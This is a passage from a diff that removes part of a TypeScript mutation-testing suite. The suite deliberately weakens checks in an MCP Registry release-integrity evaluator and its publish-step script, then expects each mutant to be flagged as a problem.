-        anchor: "const match = /^(0|[1-9]\\d*)\\.(0|[1-9]\\d*)\\.(0|[1-9]\\d*)$/u.exec(value);",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m007",
-      root: releaseMutationM007,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM007
-          },
-          expectation: {
-            id: "release.expectation.m007.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM008 = releaseMutationPlan.registerMutation("release.m008", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "Array.from(server.description).length > 100",
-      replacement: "Array.from(server.description).length > 1000",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "Array.from(server.description).length > 100",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m008",
-      root: releaseMutationM008,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM008
-          },
-          expectation: {
-            id: "release.expectation.m008.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM009 = releaseMutationPlan.registerMutation("release.m009", {
-      mode: "all",
-      source: releaseIntegritySource,
-      needle: "server.$schema !== MCP_REGISTRY_IDENTITY.schema",
-      replacement: "false",
-      expectedOccurrences: 2,
-      witness: {
-        kind: "token",
-        anchor: "server.$schema !== MCP_REGISTRY_IDENTITY.schema",
-        before: 2,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m009",
-      root: releaseMutationM009,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM009
-          },
-          expectation: {
-            id: "release.expectation.m009.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM010 = releaseMutationPlan.registerMutation("release.m010", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: 'transport.type !== "stdio"',
-      replacement: "false",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'transport.type !== "stdio"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m010",
-      root: releaseMutationM010,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM010
-          },
-          expectation: {
-            id: "release.expectation.m010.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM011 = releaseMutationPlan.registerMutation("release.m011", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "const server = assertObservedMcpRegistryServerSchema(",
-      replacement: "const server = assertMcpRegistryServerShape(",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "const server = assertObservedMcpRegistryServerSchema(",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m011",
-      root: releaseMutationM011,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM011
-          },
-          expectation: {
-            id: "release.expectation.m011.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM012 = releaseMutationPlan.registerMutation("release.m012", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: 'assertCanonicalExpectedMcpRegistryManifest(server, "expected local server manifest")',
-      replacement: "void server",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'assertCanonicalExpectedMcpRegistryManifest(server, "expected local server manifest")',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m012",
-      root: releaseMutationM012,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM012
-          },
-          expectation: {
-            id: "release.expectation.m012.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM013 = releaseMutationPlan.registerMutation("release.m013", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "packageEntry.runtimeArguments.length !== 2",
-      replacement: "packageEntry.runtimeArguments.length < 1",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "packageEntry.runtimeArguments.length !== 2",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m013",
-      root: releaseMutationM013,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM013
-          },
-          expectation: {
-            id: "release.expectation.m013.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM014 = releaseMutationPlan.registerMutation("release.m014", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: '["type", "valueHint", "value", "description", "isRequired", "format"]',
-      replacement: '["type", "valueHint", "value"]',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: '["type", "valueHint", "value", "description", "isRequired", "format"]',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m014",
-      root: releaseMutationM014,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM014
-          },
-          expectation: {
-            id: "release.expectation.m014.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM015 = releaseMutationPlan.registerMutation("release.m015", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: 'assertExactRecord(input, ["expected", "exact", "latest"]',
-      replacement: 'assertExactRecord(input, ["expected", "exact"]',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'assertExactRecord(input, ["expected", "exact", "latest"]',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m015",
-      root: releaseMutationM015,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM015
-          },
-          expectation: {
-            id: "release.expectation.m015.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM016 = releaseMutationPlan.registerMutation("release.m016", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: '["requestUrl", "curlExit", "httpStatus", "contentType", "body"]',
-      replacement: '["requestUrl", "httpStatus", "contentType", "body"]',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: '["requestUrl", "curlExit", "httpStatus", "contentType", "body"]',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m016",
-      root: releaseMutationM016,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM016
-          },
-          expectation: {
-            id: "release.expectation.m016.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM017 = releaseMutationPlan.registerMutation("release.m017", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "encodeURIComponent(expected.package.mcpName)",
-      replacement: "expected.package.mcpName",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "encodeURIComponent(expected.package.mcpName)",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m017",
-      root: releaseMutationM017,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM017
-          },
-          expectation: {
-            id: "release.expectation.m017.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM018 = releaseMutationPlan.registerMutation("release.m018", {
-      mode: "all",
-      source: releaseIntegritySource,
-      needle: "?include_deleted=true",
-      replacement: "?include_deleted=false",
-      expectedOccurrences: 2,
-      witness: {
-        kind: "token",
-        anchor: "?include_deleted=true",
-        before: 2,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m018",
-      root: releaseMutationM018,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM018
-          },
-          expectation: {
-            id: "release.expectation.m018.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM019 = releaseMutationPlan.registerMutation("release.m019", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: 'envelope.contentType !== "application/json"',
-      replacement: "false",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'envelope.contentType !== "application/json"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m019",
-      root: releaseMutationM019,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM019
-          },
-          expectation: {
-            id: "release.expectation.m019.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM020 = releaseMutationPlan.registerMutation("release.m020", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: 'envelope.contentType !== "application/problem+json"',
-      replacement: "false",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'envelope.contentType !== "application/problem+json"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m020",
-      root: releaseMutationM020,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM020
-          },
-          expectation: {
-            id: "release.expectation.m020.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM021 = releaseMutationPlan.registerMutation("release.m021", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: '["detail", "status", "title"]',
-      replacement: '["detail", "title"]',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: '["detail", "status", "title"]',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m021",
-      root: releaseMutationM021,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM021
-          },
-          expectation: {
-            id: "release.expectation.m021.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM022 = releaseMutationPlan.registerMutation("release.m022", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: 'problem.detail !== "Server not found"',
-      replacement: "false",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'problem.detail !== "Server not found"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m022",
-      root: releaseMutationM022,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM022
-          },
-          expectation: {
-            id: "release.expectation.m022.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM023 = releaseMutationPlan.registerMutation("release.m023", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: 'problem.status !== 404 || problem.title !== "Not Found"',
-      replacement: "false",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'problem.status !== 404 || problem.title !== "Not Found"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m023",
-      root: releaseMutationM023,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM023
-          },
-          expectation: {
-            id: "release.expectation.m023.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM024 = releaseMutationPlan.registerMutation("release.m024", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: '["isLatest", "publishedAt", "status", "statusChangedAt"]',
-      replacement: '["status"]',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: '["isLatest", "publishedAt", "status", "statusChangedAt"]',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m024",
-      root: releaseMutationM024,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM024
-          },
-          expectation: {
-            id: "release.expectation.m024.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM025 = releaseMutationPlan.registerMutation("release.m025", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: '["active", "deprecated", "deleted"]',
-      replacement: '["active"]',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: '["active", "deprecated", "deleted"]',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m025",
-      root: releaseMutationM025,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM025
-          },
-          expectation: {
-            id: "release.expectation.m025.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM026 = releaseMutationPlan.registerMutation("release.m026", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: 'typeof metadata.isLatest !== "boolean"',
-      replacement: "false",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'typeof metadata.isLatest !== "boolean"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m026",
-      root: releaseMutationM026,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM026
-          },
-          expectation: {
-            id: "release.expectation.m026.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM027 = releaseMutationPlan.registerMutation("release.m027", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "assertRfc3339Timestamp(metadata.publishedAt",
-      replacement: "void(",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "assertRfc3339Timestamp(metadata.publishedAt",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m027",
-      root: releaseMutationM027,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM027
-          },
-          expectation: {
-            id: "release.expectation.m027.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM028 = releaseMutationPlan.registerMutation("release.m028", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "assertRfc3339Timestamp(metadata.statusChangedAt",
-      replacement: "void(",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "assertRfc3339Timestamp(metadata.statusChangedAt",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m028",
-      root: releaseMutationM028,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM028
-          },
-          expectation: {
-            id: "release.expectation.m028.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM029 = releaseMutationPlan.registerMutation("release.m029", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "Array.from(metadata.statusMessage).length > 500",
-      replacement: "Array.from(metadata.statusMessage).length > 5000",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "Array.from(metadata.statusMessage).length > 500",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m029",
-      root: releaseMutationM029,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM029
-          },
-          expectation: {
-            id: "release.expectation.m029.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM030 = releaseMutationPlan.registerMutation("release.m030", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: 'observation.official.status === "deleted"',
-      replacement: "false",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'observation.official.status === "deleted"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m030",
-      root: releaseMutationM030,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM030
-          },
-          expectation: {
-            id: "release.expectation.m030.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM031 = releaseMutationPlan.registerMutation("release.m031", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: 'observation.official.status === "deprecated"',
-      replacement: "false",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'observation.official.status === "deprecated"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m031",
-      root: releaseMutationM031,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM031
-          },
-          expectation: {
-            id: "release.expectation.m031.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM032 = releaseMutationPlan.registerMutation("release.m032", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "!isDeepStrictEqual(exact.server, expected.server)",
-      replacement: "false",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "!isDeepStrictEqual(exact.server, expected.server)",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m032",
-      root: releaseMutationM032,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM032
-          },
-          expectation: {
-            id: "release.expectation.m032.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM033 = releaseMutationPlan.registerMutation("release.m033", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "!isDeepStrictEqual(latest.server, expected.server)",
-      replacement: "false",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "!isDeepStrictEqual(latest.server, expected.server)",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m033",
-      root: releaseMutationM033,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM033
-          },
-          expectation: {
-            id: "release.expectation.m033.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM034 = releaseMutationPlan.registerMutation("release.m034", {
-      mode: "all",
-      source: releaseIntegritySource,
-      needle: "!isDeepStrictEqual(exact.response, latest.response)",
-      replacement: "false",
-      expectedOccurrences: 2,
-      witness: {
-        kind: "token",
-        anchor: "!isDeepStrictEqual(exact.response, latest.response)",
-        before: 2,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m034",
-      root: releaseMutationM034,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM034
-          },
-          expectation: {
-            id: "release.expectation.m034.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM035 = releaseMutationPlan.registerMutation("release.m035", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: 'phase === "convergence" && (status === 429 || status >= 500)',
-      replacement: 'phase === "convergence"',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'phase === "convergence" && (status === 429 || status >= 500)',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m035",
-      root: releaseMutationM035,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM035
-          },
-          expectation: {
-            id: "release.expectation.m035.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM036 = releaseMutationPlan.registerMutation("release.m036", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: '} else if (mode === "mcp-registry-state")',
-      replacement: '} else if (mode === "mcp-registry-read")',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: '} else if (mode === "mcp-registry-state")',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m036",
-      root: releaseMutationM036,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM036
-          },
-          expectation: {
-            id: "release.expectation.m036.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM037 = releaseMutationPlan.registerMutation("release.m037", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "evaluateMcpRegistryState(payload, first)",
-      replacement: "evaluateMcpRegistryState(payload, second)",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "evaluateMcpRegistryState(payload, first)",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m037",
-      root: releaseMutationM037,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM037
-          },
-          expectation: {
-            id: "release.expectation.m037.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const registryReleaseDocument = yamlRecord(load(mcpbInputs.release));
-    const registryReleaseJob = yamlRecord(yamlRecord(registryReleaseDocument?.jobs)?.mcp_registry);
-    const registryReleaseSteps = yamlSteps(registryReleaseJob ?? {});
-    const registryReleasePermissions = yamlRecord(registryReleaseJob?.permissions) ?? {};
-    const registryStep = namedStep(registryReleaseSteps, MCP_REGISTRY_STEP_NAME);
-    expect(mcpRegistryContractProblems(registryReleaseSteps, mcpbInputs.integrity, registryReleasePermissions)).toEqual(
-      []
-    );
-    expect(registryStep).toBeDefined();
-    if (registryStep === undefined) throw new Error("MCP Registry release step is missing from the baseline");
-    const registryRun = runBody(registryStep);
-    expect(Object.isFrozen(MCP_REGISTRY_EXACT_STEP_ENV)).toBe(true);
-    expect(Object.isFrozen(MCP_REGISTRY_EXACT_STEP_METADATA)).toBe(true);
-    expect(mcpRegistryRunProblems(registryRun, mcpbInputs.integrity)).toEqual([]);
-    const registryPublishStepSource = releaseMutationPlan.registerSource("workflow.registry-publish-step", registryRun);
-    const releaseMutationM108 = releaseMutationPlan.registerMutation("release.m108", {
-      mode: "first",
-      source: registryPublishStepSource,
-      needle: 'require_job_reserve 2200 "MCP Registry publish and convergence"',
-      replacement: 'for replay in {1..2}; do\n  require_job_reserve 2200 "MCP Registry publish and convergence"',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'for replay in {1..2}; do\n  require_job_reserve 2200 "MCP Registry publish and convergence"',
-        before: 0,
-        after: 1
-      }
-    });
-    const releaseMutationM107 = releaseMutationPlan.registerMutation("release.m107", {
-      mode: "first",
-      source: releaseMutationM108,
-      needle: 'echo "MCP Registry exact publication is confirmed for $MCP_NAME@$VERSION"',
-      replacement: 'echo "MCP Registry exact publication is confirmed for $MCP_NAME@$VERSION"\ndone',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'echo "MCP Registry exact publication is confirmed for $MCP_NAME@$VERSION"\ndone',
-        before: 0,
-        after: 1
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m107",
-      root: releaseMutationM107,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.step.run",
-            baseline: registryPublishStepSource,
-            mutant: releaseMutationM107,
-            integrity: releaseIntegritySource
-          },
-          expectation: {
-            id: "release.expectation.m107.primary",
-            kind: "problem",
-            problem:
-              "stable MCP Registry publication must bind exact source manifests, one pinned publisher write, and bounded readback"
-          }
-        }
-      ]
-    });
-    const releaseMutationM109 = releaseMutationPlan.registerMutation("release.m109", {
-      mode: "first",
-      source: registryPublishStepSource,
-      needle: "MCP_REGISTRY_CONFIRMED=false",
-      replacement: "MCP_REGISTRY_CONFIRMED=false\nMCP_REGISTRY_CONFIRMED=true",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "MCP_REGISTRY_CONFIRMED=false\nMCP_REGISTRY_CONFIRMED=true",
-        before: 0,
-        after: 1
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m109",
-      root: releaseMutationM109,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.step.run",
-            baseline: registryPublishStepSource,
-            mutant: releaseMutationM109,
-            integrity: releaseIntegritySource
-          },
-          expectation: {
-            id: "release.expectation.m109.primary",
-            kind: "problem",
-            problem:
-              "stable MCP Registry publication must bind exact source manifests, one pinned publisher write, and bounded readback"
-          }
-        }
-      ]
-    });
-    const releaseMutationM110 = releaseMutationPlan.registerMutation("release.m110", {
-      mode: "first",
-      source: registryPublishStepSource,
-      needle: '[ "$MCP_PUBLISH_ATTEMPTED" != "true" ] || [ "$MCP_REGISTRY_CONFIRMED" != "true" ]',
-      replacement: '[ "$MCP_PUBLISH_ATTEMPTED" != "true" ] && [ "$MCP_REGISTRY_CONFIRMED" != "true" ]',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: '[ "$MCP_PUBLISH_ATTEMPTED" != "true" ] || [ "$MCP_REGISTRY_CONFIRMED" != "true" ]',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m110",
-      root: releaseMutationM110,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.step.run",
-            baseline: registryPublishStepSource,
-            mutant: releaseMutationM110,
-            integrity: releaseIntegritySource
-          },
-          expectation: {
-            id: "release.expectation.m110.primary",
-            kind: "problem",
-            problem:
-              "stable MCP Registry publication must bind exact source manifests, one pinned publisher write, and bounded readback"
-          }
-        }
-      ]
-    });
-    const releaseMutationM111 = releaseMutationPlan.registerMutation("release.m111", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: 'phase === "convergence" && (status === 429 || status >= 500)',
-      replacement: 'phase === "convergence"',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'phase === "convergence" && (status === 429 || status >= 500)',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m111",
-      root: releaseMutationM111,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.step.integrity",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM111,
-            run: registryPublishStepSource
-          },
-          expectation: {
-            id: "release.expectation.m111.primary",
-            kind: "problem",
-            problem:
